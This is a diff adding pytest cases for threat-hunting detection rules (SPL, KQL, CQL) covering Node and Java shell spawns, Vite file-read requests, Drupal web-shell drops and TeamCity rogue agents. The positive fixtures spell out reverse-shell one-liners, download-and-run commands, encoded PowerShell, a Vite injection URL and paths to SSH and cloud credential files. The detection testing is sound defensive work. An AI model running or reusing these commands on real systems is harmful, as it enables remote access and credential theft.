@@ -246,6 +246,15 @@ NODE_CASES = [
     ("sh", '/bin/sh -c "bash -i >& /dev/tcp/203.0.113.9/443 0>&1"', "node", "", "Reverse Shell"),
     ("sh", 'sh -c "/usr/bin/id"', "node", "", "Recon"),
     ("sh", 'sh -c "/usr/bin/id"', "nodejs", "", "Recon"),
+    ("sh", "sh -c id", "node", "", "Recon"),
+    ("sh", 'sh -c "id;whoami"', "node", "", "Recon"),
+    ("nc", "nc -e /bin/sh 10.1.1.1 4444", "node", "", "Reverse Shell"),
+    ("ncat.exe", "ncat.exe -e cmd.exe 1.2.3.4 443", "node.exe", "", "Reverse Shell"),
+    ("sh", 'sh -c "nc -e /bin/sh 10.1.1.1 4444"', "node", "", "Reverse Shell"),
+    ("sh", 'sh -c "sh -i >& /dev/udp/1.2.3.4/53 0>&1"', "node", "", "Reverse Shell"),
+    ("sh", 'bash -c "exec 3<>/dev/udp/1.2.3.4/53"', "node", "", "Reverse Shell"),
+    ("powershell.exe", 'powershell -c "irm http://1.2.3.4/a.ps1|iex"', "node.exe", "", "Download"),
+    ("powershell.exe", "powershell -c Invoke-RestMethod http://1.2.3.4/a -OutFile a.exe", "node.exe", "", "Download"),
     # benign developer activity under node: must NOT match
     ("cmd.exe", 'cmd.exe /d /s /c "git rev-parse --short HEAD"', "node.exe", "", None),
     ("sh", 'sh -c "vite --host 0.0.0.0 --port 5173"', "node", "", None),
@@ -253,6 +262,12 @@ NODE_CASES = [
     ("cmd.exe", "cmd /c npm run build", "node.exe", "", None),
     ("esbuild.exe", "esbuild.exe --service=0.25.0 --ping", "node.exe", "", None),
     ("cmd.exe", 'cmd.exe /c "whoami"', "explorer.exe", "", None),
+    ("sh", "/bin/sh -c id -u", "node", "", None),
+    ("sh", "/bin/sh -c ./deploy.sh -i inventory.ini", "node", "", None),
+    ("bash", "bash -c /opt/app/bin/run.sh -i 30", "node", "", None),
+    ("sh", 'sh -c "bash -i"', "node", "", "Reverse Shell"),
+    ("sh", 'sh -c "id -un"', "node", "", None),
+    ("cmd.exe", 'cmd /d /s /c "tasklist /FO CSV /NH"', "node.exe", "", None),
 ]
 
 
@@ -324,8 +339,12 @@ def test_vite_spl_requests():
     exploit = "/@id/__vite-browser-external:x%22;import('child_process').then(m=>m.execSync('whoami'))//"
     assert "sig_exploit" in vite_spl(exploit)
     assert "sig_exploit" in vite_spl("/%40id/__vite-optional-peer-dep:a%22%29%3Bimport.meta.glob%28%27/etc/*%27%29")
-    for path in ("/@fs/etc/passwd", "/@fs/C:/Users/dev/.ssh/id_rsa", "/@fs/home/dev/app/.env", "/@fs/root/.aws/credentials"):
+    for path in ("/@fs/etc/passwd", "/@fs/C:/Users/dev/.ssh/id_rsa", "/@fs/home/dev/app/.env", "/@fs/root/.aws/credentials",
+                 "/@fs/C:/Windows/win.ini", "/@fs/proc/self/environ", "/@fs/C:%5CUsers%5Cdev%5C.ssh%5Cid_rsa",
+                 "/@fs/home/dev/.ssh/id_rsa", "/@fs/home/dev/app/../../../etc/passwd", "/@fs//etc/passwd"):
         assert "sig_fsread" in vite_spl(path), path
+    assert "sig_fsread" in vite_spl("/@fs/home/dev/app/.env", "import")
+    assert not vite_spl("/@fs/home/dev/app/src/etc/hosts.ts", "t=1")
     for benign in ("/@vite/client", "/@id/react", "/@id/__vite-browser-external:node:fs",
                    "/@id/__vite-optional-peer-dep:sass:vite", "/@id/__vite-optional-peer-dep:postcss-import:tailwindcss", "/@fs/home/dev/app/src/main.ts",
                    "/node_modules/.vite/deps/react.js", "/@fs/home/dev/app/src/env.ts"):
@@ -343,6 +362,195 @@ def test_cql_regex_literals_escape_slashes():
     for f in (ROOT / "cql").rglob("*.cql"):
         for body in re.findall(r"=/(.*)/i\b", f.read_text(encoding="utf-8")):
             assert not re.search(r"(?<!\\)/", body.split("/i ")[0]), (f.name, body)
+
+
+# ---------- Drupal Fail2Install (CVE-2026-132165 / CVE-2026-136716) ----------
+def drupal_spl(path, query="", raw=""):
+    """Return the sig_* names the Drupal SPL hunt sets for one request (full) or one log line (_raw)."""
+    spl = _read("spl/initial-access/drupal-fail2install-installer-reentry.spl")
+    assert spl, "Drupal SPL hunt missing"
+    vals = {"full": f"{path}?{query}", "_raw": raw}
+    return {n for n, f, rx in re.findall(r'eval (sig_\w+)=if\(match\((\w+), "((?:[^"\\]|\\.)*)"\)', spl)
+            if re.search(py(rx), vals[f])}
+
+
+def test_drupal_spl_installer_requests():
+    for path, query in (("/core/install.php", "langcode=en"), ("/index.php/core/install.php", "rewrite=ok"),
+                        ("/install.php", ""), ("/drupal/core/install.php", "profile=minimal&langcode=en"),
+                        ("/core/install.php/", "langcode=en"), ("/core/install.php/x", ""), ("/core//install.php", ""),
+                        ("https://site.example/install.php", "")):
+        assert "sig_installer" in drupal_spl(path, query), path
+    for benign in ("/core/install.php.bak", "/core/modules/x/install.txt", "/user/login", "/core/misc/drupal.js",
+                   "/node/1/install-guide", "/wp-admin/install.php", "/core/INSTALL.txt", "//wp-admin/install.php"):
+        assert not drupal_spl(benign, "a=1"), benign
+
+
+def test_drupal_spl_exhaustion_errors():
+    for line in ("PHP Fatal error: SQLSTATE[08006] [7] FATAL:  sorry, too many clients already",
+                 "FATAL: sorry, too many clients already",
+                 "Uncaught PDOException: SQLSTATE[HY000] [1040] Too many connections",
+                 "PDOException: SQLSTATE[HY000] [2002] Cannot assign requested address",
+                 "Error: EMFILE: Too many open files, open '/var/www/html/core/lib'"):
+        assert drupal_spl("/", raw=line) == {"sig_dberr"}, line
+    for line in ("SQLSTATE[HY000] [2002] Connection refused", "GET /node/1 HTTP/1.1 200", "too many clients"):
+        assert not drupal_spl("/", raw=line), line
+
+
+def drupal_kql(proc, path, cmd="", action="FileCreated"):
+    """Emulate the Drupal KQL hunt: writer process, PHP file, composer/Twig exclusions, then the case() labels."""
+    kql = _read("kql/persistence/drupal-webserver-php-drop.kql")
+    assert kql, "Drupal KQL hunt missing"
+    rx = dict(re.findall(r'let (\w+Rx) = @"([^"]+)";', kql))
+    name = re.split(r"[\\/]", path)[-1]
+    if action not in ("FileCreated", "FileModified", "FileRenamed") or not re.search(rx["WebProcRx"], proc):
+        return None
+    if not re.search(rx["PhpFileRx"], name) or "composer" in cmd.lower() or re.search(rx["TwigCacheRx"], path):
+        return None
+    case = kql[kql.index("case("):]
+    for name_rx, label in re.findall(r'FolderPath matches regex (\w+Rx), "([^"]+)"', case):
+        if re.search(rx[name_rx], path):
+            return label
+    return re.search(r'"([^"]+)"\)', case).group(1)
+
+
+def test_drupal_kql_php_drops():
+    cases = [
+        ("php-fpm8.2", "/var/www/html/sites/default/settings.php", "", "High"),
+        ("httpd", "/var/www/drupal/web/sites/example.com/settings.php", "", "High"),
+        ("w3wp.exe", r"C:\inetpub\drupal\sites\default\settings.php", "", "High"),
+        ("apache2", "/var/www/html/sites/default/files/x.php", "", "Web shell"),
+        ("php-cgi.exe", r"C:\inetpub\drupal\sites\default\files\shell.php", "", "Web shell"),
+        ("php-fpm", "/var/www/html/sites/default/files/styles/thumb/a.phtml", "", "Web shell"),
+        ("php-fpm7.4", "/var/www/html/x.php", "", "Review"),
+        ("apache2", "/var/www/html/sites/default/files/shell.php5", "", "Web shell"),
+        ("apache2", "/var/www/html/x.pht", "", "Review"),
+        ("php-fpm8.2", "/var/www/html/sites/default/files/php/twig/shell.php", "", "Web shell"),
+        ("php", "/var/www/html/core/lib/y.php", "php -r 'file_put_contents(...)'", "Review"),
+        # benign look-alikes: must NOT match
+        ("php-fpm8.2", "/var/www/html/sites/default/files/php/twig/abc_page/xyz.php", "", None),
+        ("w3wp.exe", r"C:\inetpub\drupal\sites\default\files\php\twig\abc\xyz.php", "", None),
+        ("php-fpm8.2", "/var/www/html/sites/default/files/image.png", "", None),
+        ("apache2", "/var/www/html/sites/default/files/.htaccess", "", None),
+        ("php", "/var/www/html/vendor/a/b/src/C.php", "php /usr/local/bin/composer install --no-dev", None),
+        ("explorer.exe", r"C:\inetpub\drupal\x.php", "", None),
+        ("vim", "/var/www/html/sites/default/settings.php", "", None),
+    ]
+    for proc, path, cmd, want in cases:
+        got = drupal_kql(proc, path, cmd)
+        assert (got is None) if want is None else (got and want in got), (proc, path, got, want)
+    assert drupal_kql("php-fpm", "/var/www/html/x.php", action="FileDeleted") is None
+
+
+# ---------- Apache Roller CVE-2026-129448: Java app server spawning shells (CQL) ----------
+WIN = "\\Device\\HarddiskVolume3\\Windows\\System32\\"
+PS = WIN + "WindowsPowerShell\\v1.0\\powershell.exe"
+JAVA_CASES = [
+    # attack follow-up: must match with this label
+    ("java", "/bin/bash", 'bash -c "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"', "Reverse Shell"),
+    ("java", "/bin/sh", 'sh -c "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.9 443 >/tmp/f"', "Reverse Shell"),
+    ("java", "/usr/bin/python3", "python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"203.0.113.9\",443));pty.spawn(\"sh\")'", "Reverse Shell"),
+    ("tomcat9.exe", PS, "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", "Encoded PowerShell"),
+    ("java.exe", WIN + "cmd.exe", "cmd.exe /c powershell -EncodedCommand JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwA=", "Encoded PowerShell"),
+    ("java", "/bin/sh", 'sh -c "curl -fsSL http://203.0.113.9/x.sh | bash"', "Download"),
+    ("java", "/bin/sh", 'sh -c "wget -q -O /tmp/.x http://203.0.113.9/x && chmod +x /tmp/.x"', "Download"),
+    ("java.exe", WIN + "cmd.exe", r"cmd /c certutil -urlcache -f http://203.0.113.9/a.exe C:\Windows\Temp\a.exe", "Download"),
+    ("javaw.exe", PS, "powershell -c \"IEX (New-Object Net.WebClient).DownloadString('http://x/a')\"", "Download"),
+    ("java", "/usr/bin/curl", "curl http://203.0.113.9/x -o /tmp/x", "Download"),
+    ("java.exe", WIN + "cmd.exe", "cmd.exe /c whoami", "Recon"),
+    ("java", "/bin/sh", 'sh -c "id;uname -a;hostname"', "Recon"),
+    ("java", "/bin/bash", 'bash -c "hostname && cat /etc/passwd"', "Recon"),
+    ("java.exe", WIN + "cmd.exe", 'cmd /c "hostname & ipconfig /all"', "Recon"),
+    ("java", "/bin/sh", '/bin/sh -c "cd /tmp; id"', "Recon"),
+    ("java", "/usr/bin/whoami", "whoami", "Recon"),
+    ("java", "/bin/sh", 'sh -c "id;uname -a"', "Recon"),
+    ("java", "/bin/sh", 'sh -c "cd /tmp && id && hostname"', "Recon"),
+    ("java", "/usr/bin/nc", "nc -e /bin/sh 10.1.1.1 4444", "Reverse Shell"),
+    ("java.exe", WIN + "ncat.exe", "ncat.exe -e cmd.exe 1.2.3.4 443", "Reverse Shell"),
+    ("java", "/bin/sh", 'sh -c "nc -e /bin/sh 10.1.1.1 4444"', "Reverse Shell"),
+    ("java", "/usr/bin/perl", "perl -e 'use Socket;$i=\"1.2.3.4\";socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));exec(\"/bin/sh -i\")'", "Reverse Shell"),
+    ("java", "/usr/bin/perl", "perl -MIO::Socket -e '$c=new IO::Socket::INET(PeerAddr,\"1.2.3.4:443\");system$_ while<>;'", "Reverse Shell"),
+    ("java", "/bin/sh", "sh -i >& /dev/udp/1.2.3.4/53 0>&1", "Reverse Shell"),
+    ("java.exe", PS, 'powershell -enc "JABjAGwAaQBlAG4AdAAgAD0A"', "Encoded PowerShell"),
+    ("java.exe", PS, "powershell /enc JABjAGwAaQBlAG4AdAAgAD0A", "Encoded PowerShell"),
+    ("java.exe", PS, "powershell -ec JABjAGwAaQBlAG4AdAAgAD0A", "Encoded PowerShell"),
+    ("java", "/bin/sh", 'sh -c "bash -i"', "Reverse Shell"),
+    ("java.exe", PS, "powershell \u2013enc JABjAGwAaQBlAG4AdAAgAD0A", "Encoded PowerShell"),
+    ("tomcat8.exe", WIN + "cmd.exe", "cmd /c net user", "Recon"),
+    # benign app-server / build activity: must NOT match
+    ("java", "/bin/sh", "/bin/sh /opt/tomcat/bin/catalina.sh stop", None),
+    ("java", "/bin/sh", "/bin/sh /opt/tomcat/bin/startup.sh", None),
+    ("java", "/bin/sh", 'sh -c "ulimit -n"', None),
+    ("java", "/bin/bash", 'bash -c "ps -p 1234"', None),
+    ("java.exe", WIN + "cmd.exe", "cmd /c java -version", None),
+    ("java", "/usr/bin/git", "git fetch --tags origin", None),
+    ("java", "/bin/sh", "sh -c ./gradlew test", None),
+    ("java.exe", WIN + "cmd.exe", 'cmd.exe /C "mvn -B clean install"', None),
+    ("java", "/bin/bash", "bash /usr/share/elasticsearch/bin/elasticsearch-env", None),
+    ("java", "/bin/sh", "/bin/sh /opt/kafka/bin/kafka-run-class.sh kafka.tools.GetOffsetShell", None),
+    ("java", "/bin/hostname", "hostname", None),
+    ("java", "/bin/sh", "sh -c hostname", None),
+    ("java", "/bin/sh", 'sh -c "hostname -f"', None),
+    ("java", "/bin/bash", 'bash -c "id -gn hdfs"', None),
+    ("java", "/bin/bash", 'bash -c "id -gn hdfs&& id -Gn hdfs"', None),
+    ("java", "/bin/bash", "bash -c \"id -gn 'yarn'; id -Gn 'yarn'\"", None),
+    ("java", "/bin/sh", 'sh -c "id -g u; id -G u"', None),
+    ("java.exe", PS, "powershell -File C:/deploy/deploy.ps1 -Environment ProductionWestEurope01", None),
+    ("java", "/bin/sh", "/bin/sh -c ./deploy.sh -i inventory.ini", None),
+    ("java", "/bin/bash", "bash -c /opt/app/bin/run.sh -i 30", None),
+    ("java", "/bin/bash", 'bash -c "groups jenkins"', None),
+    ("java.exe", PS, r"powershell -ExecutionPolicy Bypass -File C:\build\deploy.ps1", None),
+    ("explorer.exe", WIN + "cmd.exe", "cmd /c whoami", None),
+    ("node", "/bin/sh", 'sh -c "curl http://203.0.113.9/x"', None),
+]
+
+
+def test_roller_cql_java_shell_spawn():
+    for parent, image, cmd, want in JAVA_CASES:
+        got = cql_label("cql/execution/java-appserver-shell-spawn.cql", parent, image, cmd)
+        assert (got is None) if want is None else (got and want in got), (parent, cmd, got, want)
+
+
+# ---------- JetBrains TeamCity CVE-2026-136858: rogue build-agent registration (SPL) ----------
+def teamcity_spl(raw="", uri="", client=""):
+    """Emulate the TeamCity SPL hunt: sig_* matches, log IP rex, known-agent IPs/CIDRs, then case() labels."""
+    import ipaddress
+    spl = _read("spl/initial-access/teamcity-rogue-agent-registration.spl")
+    assert spl, "TeamCity SPL hunt missing"
+    vals = {"_raw": raw, "full": uri}
+    sig = {n: bool(re.search(py(rx), vals[f])) for n, f, rx in
+           re.findall(r'eval (sig_\w+)=if\(match\((\w+), "((?:[^"\\]|\\.)*)"\)', spl)}
+    if not client:
+        m = re.search(py(re.search(r'rex field=_raw "(.*)"', spl).group(1)).replace("(?<", "(?P<"), raw)
+        client = m.group(1) if m else ""
+    ips = re.findall(r'"([^"]+)"', re.search(r"in\(client, ([^)]*)\)", spl).group(1))
+    nets = re.findall(r'cidrmatch\("([^"]+)", client\)', spl)
+    known = client in ips or any(client and ipaddress.ip_address(client) in ipaddress.ip_network(n) for n in nets)
+    for name, need_unknown, label in re.findall(r'(sig_\w+)=1( AND known_agent=0)?, "([^"]+)"', spl):
+        if sig.get(name) and not (need_unknown and known):
+            return label, client
+    return None, client
+
+
+def test_teamcity_spl_token_mismatch():
+    for line in ('[2026-12-03 10:01:02,123]   WARN -   jetbrains.buildServer.AGENT - Agent "build-01" tried to register with different authorization token, ip: 198.51.100.7',
+                 "Agent registration refused: Different Authorization Token supplied (agent build-02, 198.51.100.8)"):
+        label, client = teamcity_spl(raw=line)
+        assert label and "token" in label.lower(), line
+        assert client.startswith("198.51.100."), (line, client)
+    for line in ("Agent build-01 registered, ip: 10.0.0.11", "Authorization token for agent build-01 is empty"):
+        assert teamcity_spl(raw=line)[0] is None, line
+
+
+def test_teamcity_spl_agent_requests():
+    for uri, ip in (("/app/agents/v1/agents/register", "198.51.100.7"), ("/app/agents", "198.51.100.7"),
+                    ("https://tc.example.com/app/agents/v1/commands/next", "203.0.113.5"), ("/APP/AGENTS/v1/x", "203.0.113.6"),
+                    ("/app/agents;jsessionid=x/v1/register", "198.51.100.7"), ("//app/agents/v1/register", "198.51.100.7"),
+                    ("/app//agents/v1/register", "198.51.100.7")):
+        label, _ = teamcity_spl(uri=uri, client=ip)
+        assert label and "known" in label.lower(), (uri, label)
+    for uri, ip in (("/app/agents/v1/commands/next", "10.0.0.11"), ("/app/agents/v1/agents/register", "10.20.30.44"),
+                    ("/app/rest/agents", "198.51.100.7"), ("/app/agentsfoo", "198.51.100.7"), ("/login.html", "198.51.100.7")):
+        assert teamcity_spl(uri=uri, client=ip)[0] is None, (uri, ip)
 
 
 if __name__ == "__main__":
